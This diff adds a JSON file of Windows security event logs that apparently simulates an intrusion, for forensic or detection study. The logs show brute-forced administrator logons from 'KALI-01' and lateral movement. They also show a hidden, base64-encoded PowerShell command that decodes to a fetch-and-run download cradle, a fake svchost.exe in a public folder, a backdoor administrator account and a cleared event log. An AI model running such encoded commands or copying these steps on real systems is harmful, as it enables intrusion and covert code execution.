@@ -1,0 +1,232 @@
+[
+  {
+    "TimeCreated": "2026-12-20T02:11:03.4821140Z",
+    "Id": 4625,
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "LevelDisplayName": "Information",
+    "MachineName": "DC01.corp.local",
+    "EventData": {
+      "TargetUserName": "administrator",
+      "IpAddress": "10.10.4.51",
+      "LogonType": "3",
+      "Status": "0xc000006d",
+      "SubStatus": "0xc000006a",
+      "WorkstationName": "KALI-01"
+    }
+  },
+  {
+    "TimeCreated": "2026-12-20T02:11:41.1193020Z",
+    "Id": 4625,
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "LevelDisplayName": "Information",
+    "MachineName": "DC01.corp.local",
+    "EventData": {
+      "TargetUserName": "administrator",
+      "IpAddress": "10.10.4.51",
+      "LogonType": "3",
+      "Status": "0xc000006d",
+      "SubStatus": "0xc000006a",
+      "WorkstationName": "KALI-01"
+    }
+  },
+  {
+    "TimeCreated": "2026-12-20T02:12:07.6402280Z",
+    "Id": 4625,
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "LevelDisplayName": "Information",
+    "MachineName": "DC01.corp.local",
+    "EventData": {
+      "TargetUserName": "administrator",
+      "IpAddress": "10.10.4.51",
+      "LogonType": "3",
+      "Status": "0xc000006d",
+      "SubStatus": "0xc000006a",
+      "WorkstationName": "KALI-01"
+    }
+  },
+  {
+    "TimeCreated": "2026-12-20T02:12:39.9057710Z",
+    "Id": 4625,
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "LevelDisplayName": "Information",
+    "MachineName": "DC01.corp.local",
+    "EventData": {
+      "TargetUserName": "administrator",
+      "IpAddress": "10.10.4.51",
+      "LogonType": "3",
+      "Status": "0xc000006d",
+      "SubStatus": "0xc000006a",
+      "WorkstationName": "KALI-01"
+    }
+  },
+  {
+    "TimeCreated": "2026-12-20T02:13:02.2718300Z",
+    "Id": 4625,
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "LevelDisplayName": "Information",
+    "MachineName": "DC01.corp.local",
+    "EventData": {
+      "TargetUserName": "administrator",
+      "IpAddress": "10.10.4.51",
+      "LogonType": "3",
+      "Status": "0xc000006d",
+      "SubStatus": "0xc000006a",
+      "WorkstationName": "KALI-01"
+    }
+  },
+  {
+    "TimeCreated": "2026-12-20T02:13:28.4471190Z",
+    "Id": 4625,
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "LevelDisplayName": "Information",
+    "MachineName": "DC01.corp.local",
+    "EventData": {
+      "TargetUserName": "administrator",
+      "IpAddress": "10.10.4.51",
+      "LogonType": "3",
+      "Status": "0xc000006d",
+      "SubStatus": "0xc000006a",
+      "WorkstationName": "KALI-01"
+    }
+  },
+  {
+    "TimeCreated": "2026-12-20T02:14:10.3380420Z",
+    "Id": 4624,
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "LevelDisplayName": "Information",
+    "MachineName": "DC01.corp.local",
+    "EventData": {
+      "TargetUserName": "administrator",
+      "IpAddress": "10.10.4.51",
+      "LogonType": "3",
+      "AuthenticationPackageName": "NTLM",
+      "WorkstationName": "KALI-01"
+    }
+  },
+  {
+    "TimeCreated": "2026-12-20T02:19:44.7712050Z",
+    "Id": 4624,
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "LevelDisplayName": "Information",
+    "MachineName": "WS-014.corp.local",
+    "EventData": {
+      "TargetUserName": "svc_backup",
+      "IpAddress": "10.10.4.51",
+      "LogonType": "3",
+      "AuthenticationPackageName": "NTLM",
+      "WorkstationName": "KALI-01"
+    }
+  },
+  {
+    "TimeCreated": "2026-12-20T02:21:16.1098770Z",
+    "Id": 4624,
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "LevelDisplayName": "Information",
+    "MachineName": "FS02.corp.local",
+    "EventData": {
+      "TargetUserName": "svc_backup",
+      "IpAddress": "10.10.4.51",
+      "LogonType": "3",
+      "AuthenticationPackageName": "NTLM",
+      "WorkstationName": "KALI-01"
+    }
+  },
+  {
+    "TimeCreated": "2026-12-20T02:26:51.5520010Z",
+    "Id": 4740,
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "LevelDisplayName": "Information",
+    "MachineName": "WS-014.corp.local",
+    "EventData": {
+      "TargetUserName": "svc_backup",
+      "SubjectUserName": "DC01$",
+      "CallerComputerName": "DC01.corp.local"
+    }
+  },
+  {
+    "TimeCreated": "2026-12-20T02:31:02.8840120Z",
+    "Id": 4740,
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "LevelDisplayName": "Information",
+    "MachineName": "WS-014.corp.local",
+    "EventData": {
+      "TargetUserName": "svc_backup",
+      "SubjectUserName": "DC01$",
+      "CallerComputerName": "DC01.corp.local"
+    }
+  },
+  {
+    "TimeCreated": "2026-12-20T02:35:37.1039840Z",
+    "Id": 4740,
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "LevelDisplayName": "Information",
+    "MachineName": "WS-014.corp.local",
+    "EventData": {
+      "TargetUserName": "svc_backup",
+      "SubjectUserName": "DC01$",
+      "CallerComputerName": "DC01.corp.local"
+    }
+  },
+  {
+    "TimeCreated": "2026-12-20T02:41:05.6602310Z",
+    "Id": 4688,
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "LevelDisplayName": "Information",
+    "MachineName": "WS-014.corp.local",
+    "EventData": {
+      "SubjectUserName": "ahmed.ali",
+      "NewProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcA",
+      "ParentProcessName": "C:\\Windows\\System32\\cmd.exe"
+    }
+  },
+  {
+    "TimeCreated": "2026-12-20T02:43:20.2214500Z",
+    "Id": 4688,
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "LevelDisplayName": "Information",
+    "MachineName": "WS-014.corp.local",
+    "EventData": {
+      "SubjectUserName": "ahmed.ali",
+      "NewProcessName": "C:\\Users\\Public\\svchost.exe",
+      "CommandLine": "C:\\Users\\Public\\svchost.exe -k netsvcs",
+      "ParentProcessName": "C:\\Windows\\System32\\cmd.exe"
+    }
+  },
+  {
+    "TimeCreated": "2026-12-20T02:47:58.7751000Z",
+    "Id": 4720,
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "LevelDisplayName": "Information",
+    "MachineName": "DC01.corp.local",
+    "EventData": {
+      "TargetUserName": "helpdesk_tmp",
+      "SubjectUserName": "admin.mo",
+      "SamAccountName": "helpdesk_tmp",
+      "DisplayName": "Helpdesk Temporary"
+    }
+  },
+  {
+    "TimeCreated": "2026-12-20T02:49:12.0198230Z",
+    "Id": 4728,
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "LevelDisplayName": "Information",
+    "MachineName": "DC01.corp.local",
+    "EventData": {
+      "TargetUserName": "Administrators",
+      "MemberName": "CORP\\helpdesk_tmp",
+      "SubjectUserName": "admin.mo"
+    }
+  },
+  {
+    "TimeCreated": "2026-12-20T03:02:44.4477120Z",
+    "Id": 1102,
+    "ProviderName": "Microsoft-Windows-Eventlog",
+    "LevelDisplayName": "Information",
+    "MachineName": "FS02.corp.local",
+    "EventData": {
+      "SubjectUserName": "admin.mo",
+      "SubjectDomainName": "CORP"
+    }
+  }
+]
